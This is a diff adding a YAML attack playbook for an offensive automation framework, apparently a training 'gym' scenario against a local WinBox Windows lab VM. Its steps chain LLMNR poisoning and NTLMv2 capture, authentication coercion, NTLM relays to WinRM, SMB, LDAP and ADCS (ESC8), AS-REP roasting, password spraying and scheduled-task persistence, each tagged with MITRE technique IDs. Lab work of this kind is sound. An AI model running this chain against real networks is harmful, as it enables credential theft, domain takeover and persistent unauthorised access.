@@ -1,0 +1,154 @@
+name: apt_winbox_relay
+version: 2
+description: 'Credential-less relay golden path against the WinBox Windows gym:
+  name-resolution probe, coercion surface, LLMNR poisoning with NTLMv2 capture,
+  relay to WinRM for SYSTEM, relay to SMB for SAM, LDAP relay for RBCD, ADCS
+  ESC8 relay, anonymous AS-REP roasting, frequency-ranked spray beyond default
+  credentials and scheduled-task persistence.'
+enabled: true
+tags:
+- apt
+- gym
+- winbox
+- windows
+- smb
+- ad
+- relay
+- coercion
+- credentials
+- creds
+- lateral
+- persistence
+platforms:
+- windows
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the gym target.
+  run: assign target {target}
+- id: vm_up
+  phase: recon
+  description: Ensure the WinBox lab VM is running (full idempotent bootstrap).
+  run: winbox up
+  timeout: 3600
+- id: bind
+  phase: recon
+  description: Mirror the lab VM address into rhost.
+  run: winbox resolve
+  capture_regex: '(?P<vm_ip>\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3})'
+- id: bind_rhost
+  phase: recon
+  description: Point rhost at the lab VM when the operator left it empty.
+  run: assign rhost {vm_ip}
+  when: not rhost
+  continue_on_error: true
+- id: scan
+  phase: recon
+  description: Service scan once and reuse the XML on later runs.
+  run: lazynmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: llmnr_probe
+  phase: discovery
+  description: Passive LLMNR/NBT-NS exposure probe (T1557.001).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_llmnr_probe --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 120
+  continue_on_error: true
+- id: mitm6_probe
+  phase: discovery
+  description: IPv6 DNS-takeover readiness probe (T1557.006).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_mitm6_probe --rhost
+    {target} --lhost {lhost} --lport {lport} --port 389 --feed
+  timeout: 120
+  continue_on_error: true
+- id: coerce_scan
+  phase: discovery
+  description: Authentication-coercion surface scan (T1187).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_coercer_scan --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 240
+  continue_on_error: true
+- id: poison_capture
+  phase: cred
+  description: LLMNR/NBT-NS poisoning with NTLMv2 hash capture (T1557.001).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_llmnr_poison_capture
+    --rhost {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 180
+  continue_on_error: true
+- id: coerce_auth
+  phase: cred
+  description: Force machine authentication into the attacker listener (T1187).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_coerce_auth --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 300
+  continue_on_error: true
+- id: relay_winrm
+  phase: exploit
+  description: Relay the captured auth to WinRM for SYSTEM execution (T1550.002).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_ntlm_relay_winrm --rhost
+    {target} --lhost {lhost} --lport {lport} --port 5985 --feed
+  timeout: 300
+  continue_on_error: true
+- id: relay_smb
+  phase: exploit
+  description: Relay the captured auth to SMB for SAM extraction (T1550.002).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_ntlm_relay_smb --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 300
+  continue_on_error: true
+- id: relay_rbcd
+  phase: exploit
+  description: Relay the captured machine auth to LDAP for RBCD (T1550.002).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_ntlm_relay_ldap_rbcd
+    --rhost {target} --lhost {lhost} --lport {lport} --port 389 --feed
+  timeout: 300
+  continue_on_error: true
+- id: esc8_relay
+  phase: exploit
+  description: ADCS web-enrollment relay for a DC-grade certificate (T1550.002).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_adcs_esc8_relay --rhost
+    {target} --lhost {lhost} --lport {lport} --port 80 --feed
+  timeout: 300
+  continue_on_error: true
+- id: asrep_anon
+  phase: cred
+  description: Credential-less AS-REP roasting (T1558.004).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_asreproast_anon --rhost
+    {target} --lhost {lhost} --lport {lport} --port 389 --feed
+  timeout: 240
+  continue_on_error: true
+- id: spray
+  phase: cred
+  description: Frequency-ranked spray beyond default credentials (T1110.003).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_lazycreds_spray --rhost
+    {target} --lhost {lhost} --lport {lport} --port 5985 --feed
+  timeout: 420
+  continue_on_error: true
+- id: persist
+  phase: postexp
+  description: Scheduled-task persistence through the relayed or valid session
+    (T1053.005).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_schtasks_persist --rhost
+    {target} --lhost {lhost} --lport {lport} --port 5985 --feed
+  timeout: 180
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
+- id: snapshot
+  phase: report
+  description: Snapshot the guest for rollback after the engagement.
+  run: winbox snapshot post-engagement
+  timeout: 600
+  continue_on_error: true
